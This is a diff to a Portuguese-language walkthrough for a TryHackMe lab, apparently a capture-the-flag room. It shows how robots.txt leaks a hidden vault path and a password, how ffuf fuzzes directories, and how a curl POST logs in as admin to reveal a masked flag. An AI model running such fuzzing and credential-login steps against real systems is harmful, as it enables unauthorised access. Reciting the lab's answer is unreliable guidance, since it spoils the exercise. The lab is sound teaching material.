@@ -7,12 +7,19 @@ Inicie a **Lab Machine** e use a Kali local conectada à VPN do TryHackMe. Subst
 ```bash
 export TARGET='IP_DA_LAB_MACHINE'
 curl -I "http://$TARGET:5000/"
+```
+
+## Tarefa 1, pergunta 1 - What is the flag?
+
+### Examinar o arquivo público de caminhos
+
+```bash
 curl "http://$TARGET:5000/robots.txt"
 ```
 
 O arquivo informa `Disallow: /cupids_secret_vault/*` e traz o comentário `# cupid_arrow_2026!!!`. A regra `Disallow` não protege o caminho: ela apenas recomenda aos robôs de busca que não o indexem. O comentário também fica disponível a qualquer visitante.
 
-## 1. Encontrar o formulário administrativo
+### Encontrar o formulário administrativo
 
 Consulte o diretório citado e verifique a página de administrador:
 
@@ -28,7 +35,7 @@ ffuf -u "http://$TARGET:5000/cupids_secret_vault/FUZZ" \
   -w /usr/share/wordlists/dirb/common.txt -mc 200,301,302,401,403
 ```
 
-## 2. Usar a credencial exposta
+### Usar a credencial exposta
 
 Teste o nome de usuário `admin` com o valor do comentário do `robots.txt` no formulário. A requisição equivalente é:
 
@@ -38,13 +45,9 @@ curl -s -X POST "http://$TARGET:5000/cupids_secret_vault/administrator" \
   --data-urlencode 'password=cupid_arrow_2026!!!'
 ```
 
-Na resposta, o painel mostra **Welcome, Cupid!** e a flag. Envie a flag no campo da tarefa da sala.
+Na resposta, o painel mostra **Welcome, Cupid!** e a flag. Esse valor resolve a pergunta da sala.
 
-## Perguntas e respostas mascaradas
-
-| Tarefa | # | Pergunta | Resposta mascarada |
-| --- | --- | --- | --- |
-| 1 | 1 | What is the flag? | `THM{l0v...}` |
+Resposta: `THM{l0v...}`
 
 ## Arquivos auxiliares
 
